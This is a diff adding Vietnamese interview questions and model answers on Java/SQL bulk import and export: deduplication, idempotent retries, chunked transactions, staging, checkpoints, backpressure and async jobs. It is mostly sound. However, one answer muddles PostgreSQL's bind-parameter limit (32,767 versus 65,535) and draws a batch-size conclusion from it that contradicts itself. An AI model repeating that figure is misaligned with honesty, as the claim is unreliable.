+          Mình tách rõ hai bài toán trùng lặp: **trùng lặp nội tệp (intra-file duplicate)** (hai dòng trong cùng một file có cùng business key) và **trùng lặp liên lần nhập (inter-import duplicate)** (bản ghi trùng với dữ liệu đã có sẵn trong DB từ các lần trước), và xử lý theo quy tắc rõ ràng của hợp đồng (`REJECT`, `SKIP`, hoặc `LAST_WINS / UPSERT`).
+
+          **Cơ chế phát hiện & xử lý hai loại trùng lặp:**
+          - **1. Trùng lặp trong cùng 1 tệp:**
+            - Tệp vừa/nhỏ: lưu `Map<BusinessKey, Long> seenKeyToRow` (hoặc dùng Bloom filter/HashSet khi key ngắn) — nếu gặp lại khóa đã thấy ở dòng `12`, báo rõ lỗi `"Trùng khóa với dòng 12"`; nếu 2 dòng giống hệt nhau hoàn toàn vs khác dữ liệu (mâu thuẫn giá trị trên cùng khóa!), chính sách an toàn cho tài chính là **từ chối cả cặp mâu thuẫn** (hoặc dòng đến sau) thay vì ghi đè âm thầm.
+            - Tệp cực lớn (hàng triệu dòng không vừa RAM): nạp vào bảng staging rồi dùng SQL `ROW_NUMBER() OVER (PARTITION BY business_key ORDER BY row_num)` hoặc `GROUP BY ... HAVING COUNT(*) > 1` để bắt trùng nhanh trên đĩa/DB.
+          - **2. Trùng lặp giữa nhiều lần nhập:** Dựa vào `businessKey` kết hợp `UNIQUE` constraint ở DB để thực thi chính xác chế độ hợp đồng: `SKIP` (`ON CONFLICT DO NOTHING`), `UPSERT` (`ON CONFLICT DO UPDATE` có kiểm tra điều kiện mới hơn), hoặc `FAIL_CONFLICT`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```sql
+          -- Xử lý trùng lặp liên lần nhập nguyên tử bằng PostgreSQL UPSERT (không race condition)
+          INSERT INTO products (tenant_id, sku, name, price)
+          VALUES (?, ?, ?, ?)
+          ON CONFLICT (tenant_id, sku) DO UPDATE
+          SET name = EXCLUDED.name, price = EXCLUDED.price, updated_at = NOW();
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `INSERT ... ON CONFLICT DO UPDATE` trong cùng một lô (batch) ở PostgreSQL:** Nếu một câu SQL `INSERT` gộp nhiều dòng (hoặc batch rewrite) mà **chính trong lô đó có 2 dòng trùng `sku`**, PostgreSQL sẽ ném lỗi **`ERROR: ON CONFLICT DO UPDATE command cannot affect row a second time`**! Vì vậy **bắt buộc** phải khử/báo trùng nội tệp trước khi chạy `ON CONFLICT DO UPDATE` theo lô!
+          - Khi so sánh "trùng nội dung" (content deduplication), dùng hash SHA-256 trên tập các trường nghiệp vụ đã chuẩn hóa.
+        readmeRelated:
+          anchorList: []
+      - index: 8
+        question: "Bạn sẽ bảo đảm một tác vụ nhập có thể chạy lại sau timeout mà không tạo dữ liệu trùng hoặc cập nhật sai ra sao?"
+        knowledge: "Tính lũy đẳng (idempotency) cho tác vụ import: gắn `idempotencyKey` hoặc mã hash nội dung tệp cho job, lưu trạng thái từng bản ghi/lô đã xử lý kết hợp ràng buộc duy nhất ở DB để chạy lại sau timeout không sinh bản sao hoặc cập nhật đè sai."
+        answer: |
+          **Trả lời trực diện:**
+          Để tác vụ import chạy lại an toàn sau timeout hoặc crash giữa chừng (retryable & idempotent), mình kết hợp **hai lớp bảo vệ**: khóa `idempotencyKey` (hoặc SHA-256 nội dung tệp + ngữ cảnh) ở cấp Job, và **ràng buộc `UNIQUE` + checkpoint/UPSERT** ở cấp từng bản ghi trong DB.
+
+          **Cơ chế thiết kế tác vụ Import Idempotent:**
+          - **Cấp Job (Chống nộp trùng toàn tệp):** Khi người dùng/đối tác tải lên, tính hash nội dung tệp (hoặc yêu cầu header `Idempotency-Key`) và lưu vào bảng `import_jobs(id, idempotency_key UNIQUE, status, last_committed_row)`. Nếu nhận lại cùng `idempotencyKey` khi job trước đã `COMPLETED`, trả ngay kết quả cũ; nếu job trước đang `RUNNING`, từ chối khởi chạy song song (`409`); nếu `FAILED`/`TIMED_OUT`, cho phép phục hồi từ checkpoint.
+          - **Cấp Bản ghi (Chống ghi trùng trong DB):** Mỗi dòng được gán khóa duy nhất tự nhiên `(tenant_id, business_key)` hoặc `(import_job_id, row_number)` kèm `UNIQUE` constraint. Nếu job chạy lại xử lý trùng một lô đã commit trước đó (hoặc replay từ đầu ở chế độ `UPSERT`), DB tự động bỏ qua hoặc cập nhật lũy đẳng mà không sinh bản sao.
+          - **Chống cập nhật đè ngược (Out-of-order stale overwrite):** So sánh `sourceTimestamp` / `version` trong câu `ON CONFLICT DO UPDATE WHERE products.source_updated_at <= EXCLUDED.source_updated_at` để tệp cũ chạy lại muộn không ghi đè mất dữ liệu mới hơn!
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```sql
+          -- Lũy đẳng ngay cả khi chạy lại tệp cũ sau một bản cập nhật mới hơn
+          INSERT INTO inventory_items (tenant_id, sku, qty, source_updated_at)
+          VALUES (?, ?, ?, ?)
+          ON CONFLICT (tenant_id, sku) DO UPDATE
+          SET qty = EXCLUDED.qty, source_updated_at = EXCLUDED.source_updated_at
+          WHERE inventory_items.source_updated_at < EXCLUDED.source_updated_at;
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với chế độ `APPEND` thuần cho giao dịch tài chính:** Nếu tệp là danh sách cộng tiền (`+100,000`) mà không có `external_transaction_id` duy nhất trên từng dòng, chạy lại từ đầu sẽ cộng tiền 2 lần! Khi đó **bắt buộc** mỗi dòng phải mang mã tham chiếu duy nhất (`tx_ref`) hoặc lưu `last_committed_row` checkpoint trong cùng transaction với mỗi chunk ghi DB.
+          - Nhớ gắn khóa phân tán (distributed lock) theo `jobId` hoặc `businessScope` để hai worker không xử lý cùng một job đồng thời.
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: Giao dịch, xử lý theo lô, streaming và vòng đời tác vụ
+    questions:
+      - index: 0
+        question: "Bạn sẽ định nghĩa ranh giới giao dịch khi một tệp chứa hàng trăm nghìn bản ghi cần được ghi vào cơ sở dữ liệu như thế nào?"
+        knowledge: "Đánh đổi ranh giới giao dịch: một transaction khổng lồ cho toàn tệp gây giữ khóa lâu, phình undo log và mất toàn bộ công sức nếu lỗi ở cuối; chia nhỏ theo chunk/batch transaction (như mô hình chunk-oriented processing) giúp giới hạn phạm vi khóa và phục hồi từng lô."
+        answer: |
+          **Trả lời trực diện:**
+          Không bao giờ bọc toàn bộ hàng trăm nghìn bản ghi vào **một transaction khổng lồ duy nhất**, vì nó giữ khóa DB quá lâu, làm phình undo/MVCC log và khiến lỗi ở dòng thứ 499,999 hủy sạch toàn bộ công sức trước đó; thay vào đó mình dùng **mô hình xử lý theo từng lô (Chunk-Oriented Transactions)** (500–1,000 bản ghi/transaction) hoặc **Staging Table + Atomic Promote** nếu cần tính toàn vẹn "tất cả hoặc không có gì".
+
+          **Bảng so sánh chiến lược ranh giới giao dịch:**
+
+          | Mô hình | Phù hợp khi | Ưu & Nhược điểm |
+          |---|---|---|
+          | **Single Giant Transaction** | Chỉ tệp nhỏ (`< vài nghìn` dòng). | Toàn vẹn đơn giản nhưng treo khóa lâu, dễ `TransactionTimeout` và OOM persistence context. |
+          | **Chunk-Oriented Transaction** (Spring Batch style) | Tệp lớn chấp nhận partial/restart từ checkpoint. | Mỗi chunk 500–1,000 dòng tự commit -> giữ khóa cực ngắn, hỏng chunk nào xử lý lại đúng chunk đó. |
+          | **Staging Table + Promote** | Tệp lớn **bắt buộc** All-or-Nothing hiển thị cho user. | Ghi theo nhiều chunk nhỏ vào bảng tạm, validate xong mới chuyển sang bảng chính. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          while (reader.hasNextChunk(500)) {
+              List<ImportDto> chunk = reader.nextChunk(500);
+              txTemplate.executeWithoutResult(status -> {
+                  writer.batchUpsert(chunk);
+                  checkpointDao.saveLastRow(jobId, lastRowOf(chunk)); // Lưu checkpoint trong cùng tx
+              });
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với JPA/Hibernate khi chạy lô lớn:** Nếu dùng `EntityManager` trong vòng lặp mà quên `flush()` và `clear()` sau mỗi chunk, Persistence Context (L1 cache) giữ hết hàng trăm nghìn entity trong RAM gây `OutOfMemoryError` và chậm dần đều (`dirty checking` tốn `O(N^2)`) -> ưu tiên JDBC batch hoặc nhớ `clear()` mỗi chunk!
+          - Khi chia chunk, hãy sắp xếp thứ tự khóa ghi nhất quán (nếu cùng chạm vào bảng cha chung) để giảm nguy cơ deadlock nếu có nhiều job chạy song song.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ sử dụng vùng dữ liệu tạm và bước xác nhận để tránh công bố dữ liệu nhập chưa hoàn tất ra sao?"
+        knowledge: "Mẫu Staging Table + Promote/Publish: nạp và kiểm tra dữ liệu vào bảng tạm hoặc gắn trạng thái `PENDING`/`BATCH_ID`, chỉ chuyển trạng thái sang dữ liệu chính thức một cách nguyên tử sau khi toàn bộ các bước kiểm tra hợp lệ hoàn tất."
+        answer: |
+          **Trả lời trực diện:**
+          Để người dùng và các dịch vụ khác không bao giờ nhìn thấy dữ liệu nhập dở dang khi file 500,000 dòng mới chạy được một nửa, mình dùng mẫu **Staging Table + Atomic Promote (hoặc trạng thái `PENDING` gắn `import_batch_id`)**: toàn bộ quá trình đọc, validate và ghi lô diễn ra ở vùng tạm, rồi chỉ **công bố nguyên tử một lần** sau khi kiểm tra toàn tệp đạt 100%.
+
+          **Quy trình 3 pha Staging -> Validate -> Promote:**
+          1. **Pha 1 — Stage theo lô nhỏ:** Đọc streaming và ghi dữ liệu thô/đã parse vào bảng `staging_prices(batch_id, row_num, ...)` bằng nhiều transaction nhỏ nhẹ (không khóa bảng chính!).
+          2. **Pha 2 — Validate liên bản ghi ở Staging:** Chạy SQL kiểm tra trùng lặp nội tệp, đối chiếu khóa ngoại, tổng kiểm soát (control total) và cho phép người dùng xem tóm tắt preview trước khi xác nhận.
+          3. **Pha 3 — Atomic Promote:** Mở một transaction ngắn gọn hoặc chạy `INSERT ... SELECT` / `UPDATE ... SET is_published = true, active_batch_id = ?` (hoặc đổi pointer/view phiên bản bảng giá hiệu lực) để toàn bộ dữ liệu xuất hiện đồng thời ngay lập tức.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```sql
+          -- Pha Promote nguyên tử: chuyển đổi phiên bản bảng giá hiệu lực chỉ bằng 1 transaction cực ngắn
+          BEGIN;
+            UPDATE price_books SET status = 'ARCHIVED' WHERE status = 'ACTIVE';
+            INSERT INTO price_books (batch_id, sku, price, status)
+            SELECT batch_id, sku, price, 'ACTIVE' FROM staging_price_books WHERE batch_id = ? AND is_valid = TRUE;
+          COMMIT;
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Lợi ích kép của Staging:** Ngoài chống công bố dữ liệu nửa vời, mẫu Staging còn cho phép hỗ trợ nút **"Dry-Run / Preview trước khi Import thật"** mà không làm bẩn bảng sản xuất!
+          - Đừng quên lập lịch dọn dẹp các bản ghi cũ trong bảng `staging_*` sau `N` ngày (hoặc tách partition theo `batch_id` để `DROP PARTITION` tức thì không tốn vacuum).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ xử lý tình huống tác vụ nhập dừng giữa chừng sau khi một số lô đã được lưu thành công như thế nào?"
+        knowledge: "Cơ chế ghi nhận checkpoint (vị trí bản ghi/lô đã commit gần nhất) để hỗ trợ restartable job tiếp tục từ điểm dừng, hoặc thiết kế bước bù trừ/dọn dẹp theo `importBatchId` khi tác vụ áp dụng chính sách hủy bỏ toàn phần."
+        answer: |
+          **Trả lời trực diện:**
+          Khi tác vụ chunk-based bị ngắt giữa chừng (deploy pod, OOM, mất kết nối DB) sau khi đã commit một số lô, mình xử lý theo một trong hai cơ chế đã định sẵn trong hợp đồng: **tiếp tục từ Checkpoint** (Restartable Job) hoặc **bù trừ/dọn dẹp theo `importBatchId`** nếu chính sách yêu cầu hủy toàn bộ lần nhập đó.
+
+          **Hai cơ chế phục hồi sau khi gãy giữa chừng:**
+          - **1. Restart từ Checkpoint (tối ưu cho file rất lớn):** Trong **cùng transaction** của mỗi lô ghi DB, cập nhật `last_committed_row = N` vào bảng `import_jobs`. Khi worker khác khởi động lại job bị ngắt (`status = INTERRUPTED` / `FAILED`), nó đọc file từ đầu (streaming bỏ qua nhanh `N` dòng đầu) và chỉ bắt đầu validate/ghi từ dòng `N + 1`.
+          - **2. Bù trừ / Hủy theo `importBatchId` (khi muốn hoàn tác toàn bộ):** Mỗi bản ghi chèn mới đều gắn `import_batch_id`. Nếu tác vụ hủy hoàn toàn, chạy batch delete theo `WHERE import_batch_id = ?` (hoặc xóa trong staging table) để trả hệ thống về trạng thái sạch trước khi nhập.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          long resumeAfterRow = importJobDao.getLastCommittedRow(jobId); // VD: đã commit tới dòng 25,000
+          while (parser.hasNext()) {
+              ParsedRow row = parser.next();
+              if (row.rowNumber() <= resumeAfterRow) continue; // Bỏ qua nhanh các dòng đã commit trước khi crash
+              buffer.add(row);
+              if (buffer.size() == 500) flushChunkAndUpdateCheckpoint(jobId, buffer);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy lệch checkpoint:** Nếu lưu `last_committed_row` trong Redis hoặc file ngoài **tách rời** với transaction ghi DB, khi pod chết ngay giữa lúc DB đã commit mà Redis chưa kịp cập nhật (hoặc ngược lại), lần chạy lại sẽ bị lặp hoặc bỏ sót bản ghi! Luôn lưu checkpoint trong **cùng DB transaction** với chunk dữ liệu.
+          - Nếu tệp đầu vào không thể nhảy bỏ qua nhanh bằng byte offset (như CSV có xuống dòng trong ô), vẫn nên chạy đọc streaming bỏ qua `rowNumber <= resumeAfterRow` (rất nhanh, chỉ mất vài trăm ms cho hàng trăm nghìn dòng so với chi phí ghi DB).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ phân tích các phụ thuộc khóa ngoại và thứ tự nhập giữa nhiều loại bản ghi liên quan như thế nào?"
+        knowledge: "Phân tích đồ thị phụ thuộc khóa ngoại (DAG) giữa các thực thể (cha trước, con sau) để sắp xếp thứ tự nhập theo tầng topo, phát hiện quan hệ tự tham chiếu hoặc vòng lặp để xử lý bằng cập nhật hai pha (insert null rồi update liên kết)."
+        answer: |
+          **Trả lời trực diện:**
+          Khi tệp hoặc bộ tệp nhập chứa nhiều thực thể có liên kết khóa ngoại (như Danh mục -> Sản phẩm -> Biến thể -> Tồn kho), mình mô hình hóa các bảng thành **đồ thị có hướng không chu trình (DAG)**, sắp xếp thứ tự nhập bằng **Topological Sort (cha trước, con sau)**, và xử lý quan hệ tự tham chiếu/vòng lặp bằng **nạp hai pha (2-pass insert-then-link)**.
+
+          **Quy trình xử lý phụ thuộc khóa ngoại khi import:**
+          1. **Sắp xếp Topo (Topological Order):** Đọc metadata khóa ngoại để xếp tầng: Bảng gốc không phụ thuộc (`Categories`, `Suppliers`) nhập ở Pha 1 -> Bảng cấp 2 (`Products`) ở Pha 2 -> Bảng chi tiết (`OrderItems`) ở Pha 3. Toàn bộ thực thể cha trong một pha phải được ghi và có ID trước khi chạy pha con.
+          2. **Tự tham chiếu (Self-referencing, VD `employees.manager_id` hay `categories.parent_id`):** Ngay cả trong cùng một file CSV, nhân viên A ở dòng 1 có thể có sếp B nằm ở dòng 500! Giải pháp:
+             - **Pass 1:** Insert toàn bộ bản ghi với `manager_id = NULL` (hoặc xếp cây theo BFS từ gốc nếu dữ liệu không có chu trình).
+             - **Pass 2:** Chạy batch `UPDATE` gán lại `manager_id` sau khi tất cả bản ghi đã tồn tại trong DB.
+          3. **Chu trình giữa 2 bảng (`A -> B` và `B -> A`):** Hoặc dùng 2-pass nullable update, hoặc trên PostgreSQL dùng `DEFERRABLE INITIALLY DEFERRED` constraint để kiểm tra FK tại thời điểm `COMMIT`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Hai pha cho bảng tự tham chiếu (VD danh mục cha-con không đảm bảo thứ tự trong CSV)
+          txTemplate.executeWithoutResult(s -> {
+              categoryDao.batchUpsertWithoutParent(rows); // Pass 1: tạo đủ tất cả mã category
+              categoryDao.batchUpdateParentLinks(rows);   // Pass 2: nối parent_id an toàn không lỗi FK
+          });
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `Skip-and-Report` khi cha lỗi:** Nếu bản ghi cha ở Pha 1 bị lỗi validation và bị bỏ qua, toàn bộ các bản ghi con tham chiếu tới cha đó ở Pha 2 cũng phải bị đánh dấu lỗi phụ thuộc (`PARENT_RECORD_FAILED`) thay vì cố chạy tiếp rồi văng lỗi FK thô từ DB.
+          - Tránh tắt kiểm tra khóa ngoại toàn cục (`SET FOREIGN_KEY_CHECKS = 0`) trên production vì cực kỳ nguy hiểm cho toàn vẹn dữ liệu các kết nối khác và để lại bản ghi mồ côi.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ chọn kích thước lô phù hợp để cân bằng tốc độ ghi, áp lực bộ nhớ và khả năng phục hồi ra sao?"
+        knowledge: "Nguyên tắc chọn kích thước lô (batch/chunk size): cân bằng chi phí round-trip/commit mỗi lô (lô quá nhỏ chậm) với mức tiêu tốn RAM, thời gian giữ lock DB và chi phí rollback/xử lý lại khi lô lỗi (lô quá lớn dễ timeout/OOM)."
+        answer: |
+          **Trả lời trực diện:**
+          Kích thước lô (chunk/batch size) thường rơi vào điểm cân bằng thực tế khoảng **200–1,000 bản ghi/lô** (tùy kích thước payload mỗi dòng): đủ lớn để giảm chi phí round-trip mạng và `fsync` commit, nhưng đủ nhỏ để không tràn heap JVM, không giữ khóa DB lâu và ít tốn công xử lý lại khi một lô lỗi.
+
+          **Bảng đánh đổi theo kích thước lô:**
+
+          | Kích thước lô | Lô quá nhỏ (VD `1–10`) | Điểm cân bằng (`200–1,000`) | Lô quá lớn (VD `50,000+`) |
+          |---|---|---|---|
+          | **Tốc độ ghi & RTT** | Rất chậm vì tốn quá nhiều lượt round-trip và commit. | Tối ưu thông lượng ghi batch và gộp gói tin driver. | Giảm RTT thêm không đáng kể nhưng dễ đụng `max_allowed_packet`. |
+          | **RAM & Lock DB** | Nhẹ RAM, ít khóa. | RAM ổn định; transaction ngắn (`< 200ms`). | Tốn heap buffer, giữ khóa lâu chặn request online, phình undo log. |
+          | **Khả năng phục hồi** | Tốn ít công retry. | Lỗi 1 dòng trong lô chỉ cần kiểm lại đúng 200–1,000 dòng. | Hỏng 1 dòng ở cuối lô làm rollback và đọc lại cả chục nghìn dòng. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Tách kích thước theo độ nặng bản ghi:
+          // - Bảng nhẹ (3-5 cột số/mã): chunkSize = 1000
+          // - Bảng nặng (nhiều cột văn bản/JSON lồng nhau): chunkSize = 200
+          int chunkSize = recordAvgBytes > 4096 ? 200 : 1000;
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy số lượng tham số SQL tối đa:** PostgreSQL giới hạn tối đa `32,767` (tức `65,535` / `Short.MAX_VALUE` trên giao thức wire) tham số `?` trong **một** câu multi-row `INSERT`! Nếu một bảng có 40 cột và batch rewrite gộp `1,000` dòng (`40 * 1,000 = 40,000` tham số) -> sẽ nổ lỗi ngay nếu không giới hạn `chunkSize <= 500`!
+          - Không chọn `chunkSize` theo cảm tính; luôn chạy benchmark thực tế đo `records/sec` và `p95 batch commit ms` ở các mức `100`, `500`, `1000`, `2000`.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ áp dụng cơ chế backpressure để nguồn đọc nhanh không làm quá tải bước xác minh hoặc ghi dữ liệu như thế nào?"
+        knowledge: "Cơ chế backpressure trong pipeline đồng thời: dùng hàng đợi hữu hạn (bounded queue), kéo theo nhu cầu (pull-based streaming/Reactive Streams) hoặc cơ chế chặn luồng đọc khi bước validate/ghi DB chậm lại để giữ bộ nhớ ổn định."
+        answer: |
+          **Trả lời trực diện:**
+          Để luồng đọc tệp từ đĩa/S3 (rất nhanh) không bơm tràn RAM khi bước tra cứu DB hoặc ghi batch (chậm hơn) chưa kịp xử lý, mình dùng **mô hình kéo đồng bộ (pull-based streaming)** cho pipeline đơn luồng, hoặc **hàng đợi hữu hạn `BlockingQueue` (bounded queue) / `Semaphore`** làm backpressure khi tách producer-consumer đa luồng.
+
+          **Cơ chế tạo backpressure trong Java:**
+          - **Pull-based trong cùng luồng (đơn giản & hiệu quả nhất):** Vòng lặp chỉ gọi `parser.nextRecord()` khi buffer lô hiện tại đã xử lý và ghi xong -> bộ đọc tự nhiên bị hãm tốc theo tốc độ ghi DB, RAM luôn cố định `O(chunkSize)`.
+          - **Producer-Consumer đa luồng với `ArrayBlockingQueue` hữu hạn:** Nếu tách riêng luồng đọc/parse và nhóm worker ghi DB song song, tuyệt đối **không** dùng `LinkedBlockingQueue()` không giới hạn (mặc định `Integer.MAX_VALUE` sẽ tích hàng triệu DTO trong RAM gây OOM!). Dùng `new ArrayBlockingQueue<>(capacity)` (VD chứa tối đa `10` chunks): khi queue đầy, `queue.put(chunk)` tự động **chặn (block)** luồng đọc lại cho tới khi worker tiêu thụ bớt.
+          - **Reactive Streams / WebFlux:** Dùng `Flux.generate` hoặc `Subscriber.request(n)` để hạ tầng chỉ kéo đúng `n` phần tử khi sink sẵn sàng.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Bounded queue chứa tối đa 8 lô -> luồng đọc tự dừng khi DB ghi chưa kịp
+          BlockingQueue<List<ImportDto>> boundedQueue = new ArrayBlockingQueue<>(8);
+          // Producer thread:
+          boundedQueue.put(chunk); // Block tự nhiên tạo backpressure nếu queue đủ 8 lô
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `Files.lines()` / `Stream.parallel()`:** Đẩy dữ liệu import vào `parallelStream()` dùng `ForkJoinPool.commonPool()` vừa mất kiểm soát thứ tự, vừa làm nghẽn các tác vụ khác của ứng dụng và dễ làm cạn connection pool DB!
+          - Khi consumer gặp lỗi chết giữa chừng với `ArrayBlockingQueue`, nhớ truyền **poison pill** hoặc kiểm tra cờ hủy/timeout `offer(chunk, timeout)` để producer không bị treo block vĩnh viễn tại `put()`.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ đóng đúng các tài nguyên đọc ghi và quản lý lỗi phát sinh trong quá trình đóng stream Java ra sao?"
+        knowledge: "Quản lý tài nguyên an toàn trong Java bằng `try-with-resources` cho mọi `InputStream`/`OutputStream`/`Reader`/`Writer` và parser, hiểu cơ chế suppressed exceptions khi lỗi xảy ra đồng thời ở thân khối xử lý và trong phương thức `close()`."
+        answer: |
+          **Trả lời trực diện:**
+          Mọi luồng I/O (`InputStream`, `Reader`, `OutputStream`, `Writer`, `CSVParser`, `Workbook`) đều phải đặt trong **`try-with-resources`** để Java tự động đóng ngược thứ tự kể cả khi có lỗi, đồng thời bảo toàn ngoại lệ gốc nếu hàm `close()` cũng ném lỗi thông qua **`getSuppressed()`** — riêng với luồng **export (ghi file)** cần chú ý không để lỗi trong `close()` (khi flush buffer cuối) bị nuốt mất.
+
+          **Cơ chế đóng stream & xử lý lỗi khi `close()`:**
+          - **Thứ tự đóng & `flush()` ngầm:** Khi ghi qua `BufferedOutputStream` hoặc `OutputStreamWriter` / `GZIPOutputStream`, phần dữ liệu cuối cùng còn nằm trong buffer chỉ thực sự đẩy xuống đĩa/socket lúc `flush()` và `close()`. Nếu đĩa đầy hoặc client ngắt tải giữa chừng, chính lệnh `close()` có thể ném `IOException`!
+          - **Bảo toàn lỗi gốc (`Suppressed Exceptions`):** Nếu khối `try` ném `ParseException` rồi khi thoát `try`, `reader.close()` ném thêm `IOException`: `ParseException` vẫn là ngoại lệ chính được ném ra, còn `IOException` được gắn vào `parseEx.getSuppressed()`, tránh che khuất nguyên nhân gốc như mẫu `try-finally` cũ.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          try (OutputStream rawOut = Files.newOutputStream(exportPath);
+               BufferedWriter writer = new BufferedWriter(new OutputStreamWriter(rawOut, StandardCharsets.UTF_8));
+               CSVPrinter printer = new CSVPrinter(writer, CSVFormat.RFC4180)) {
+              streamRowsToCsv(printer);
+              printer.flush(); // Chủ động flush để bắt lỗi I/O ghi đĩa trước khi thoát
+          } // Tự đóng ngược: printer -> writer -> rawOut
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy đóng một phần khi bọc decorator:** Nếu tạo `new BufferedReader(new InputStreamReader(Files.newInputStream(p)))` trên **một dòng** mà `InputStreamReader` ném lỗi trong constructor, `InputStream` bên trong chưa kịp đóng -> nên khai báo tách từng biến trong `try (InputStream in = ...; Reader r = ...)`!
+          - Khi **export streaming qua HTTP `OutputStream`**, tuyệt đối **không** tự ý đóng `response.getOutputStream()` nếu servlet container quản lý, hoặc phải cẩn thận khi `IOException` xảy ra sau khi đã gửi HTTP `200 OK` (lúc này không thể đổi sang trả JSON lỗi `500` được nữa, chỉ có thể log và dọn file tạm).
+        readmeRelated:
+          anchorList: []
+      - index: 7
+        question: "Bạn sẽ thiết kế tác vụ import/export chạy nền có thể theo dõi tiến độ, hủy và tiếp tục an toàn như thế nào?"
+        knowledge: "Kiến trúc tác vụ bất đồng bộ (async job): tách API nộp job trả về `jobId` ngay, lưu trạng thái tiến độ (`QUEUED`, `RUNNING`, số dòng đã xử lý, `CANCELLED`, `FAILED`), hỗ trợ hủy hợp tác qua cờ kiểm tra định kỳ tại ranh giới lô và lưu checkpoint cho phép chạy tiếp."
+        answer: |
+          **Trả lời trực diện:**
+          Với tệp lớn chạy mất nhiều phút, không giữ kết nối HTTP đồng bộ (dễ timeout ở gateway/reverse proxy) mà chuyển sang **kiến trúc Async Job**: API nộp tệp trả ngay `202 Accepted` kèm `jobId`, worker nền xử lý theo chunk cập nhật tiến độ vào DB, kiểm tra cờ hủy tại ranh giới mỗi chunk (cooperative cancellation) và ghi checkpoint để hỗ trợ resume.
+
+          **Vòng đời & trạng thái của Async Import/Export Job:**
+          1. **Nộp tác vụ (`POST /imports` -> `202 Accepted`):** Tải tệp lên Object Storage (hoặc lưu tạm an toàn), tạo bản ghi `import_jobs(id, status='QUEUED', total_bytes, processed_rows=0, last_checkpoint=0)`, đẩy `jobId` vào hàng đợi (Kafka/RabbitMQ/DB job queue) và trả ngay `jobId` + endpoint polling `/imports/{jobId}`.
+          2. **Theo dõi tiến độ (`GET /imports/{jobId}`):** Trả về trạng thái (`QUEUED -> RUNNING -> COMPLETED | PARTIAL_SUCCESS | CANCELLED | FAILED`), số dòng đã xử lý, % hoàn thành (tính theo `bytesRead / totalBytes` khi chưa biết trước tổng số dòng CSV!), và link báo cáo lỗi khi xong.
+          3. **Hủy hợp tác (Cooperative Cancellation) & Tiếp tục (Resume):** Khi người dùng gọi `POST /imports/{jobId}/cancel`, API đặt `cancel_requested = true` (hoặc `status = CANCELLING`). Worker chỉ kiểm tra cờ này **tại ranh giới giữa các chunk** để hoàn tất gọn chunk đang dở, lưu `last_committed_row` rồi chuyển sang `CANCELLED` (và không hủy ngang bằng `Thread.stop()` làm hỏng dữ liệu!). Khi bấm "Tiếp tục", worker đọc tiếp từ `last_committed_row + 1`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          while (reader.hasNextChunk(500)) {
+              if (jobDao.isCancelRequested(jobId) || Thread.currentThread().isInterrupted()) {
+                  jobDao.markCancelledAtCheckpoint(jobId, lastCommittedRow);
+                  return; // Dừng sạch tại ranh giới chunk, giữ nguyên dữ liệu các lô trước (hoặc dọn nếu rollback)
+              }
+              processAndCommitChunk(jobId, reader.nextChunk(500));
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy quên Heartbeat / Lease cho Worker:** Nếu pod worker bị OOMKilled giữa chừng mà chưa kịp đổi trạng thái job khỏi `RUNNING`, job sẽ bị treo vĩnh viễn ở `RUNNING`! Cần cột `heartbeat_at` cập nhật sau mỗi chunk và một job quét dọn tự đánh dấu `TIMED_OUT/INTERRUPTED` để phục hồi khi `heartbeat_at` quá hạn.
+          - Để tránh tấn công mở quá nhiều job nặng cùng lúc, giới hạn số job `RUNNING` đồng thời theo từng `tenantId`.
+        readmeRelated:
+          anchorList: []
+  - groupID: 6
+    groupName: Bảo mật, nhất quán xuất dữ liệu, kiểm thử và vận hành
+    questions:
+      - index: 0
+        question: "Bạn sẽ kiểm soát dung lượng tệp, số cột, độ sâu lồng nhau và giới hạn thời gian để chống đầu vào gây cạn kiệt tài nguyên ra sao?"
+        knowledge: "Phòng chống tấn công cạn kiệt tài nguyên (DoS): giới hạn kích thước tệp/tổng số dòng, giới hạn số cột và độ sâu lồng nhau (JSON/XML depth limit), kiểm soát tỷ lệ nén chống zip bomb (`.xlsx`/`.zip`), và đặt timeout ở từng pha đọc-xử lý."
+        answer: |
+          **Trả lời trực diện:**
+          Tệp nhập là đầu vào không đáng tin cậy có thể chứa JSON lồng 10,000 cấp, XML Billion Laughs hay Excel `.xlsx` thực chất là **Zip Bomb** (file 50KB giải nén thành 10GB XML); mình kiểm soát bằng **giới hạn cứng ở mọi lớp** (`maxFileSize`, `maxRows`, `maxColumns`, `maxNestingDepth`, `ZipSecureFile.setMinInflateRatio`, và `jobTimeout`).
+
+          **Các giới hạn phòng chống DoS theo định dạng:**
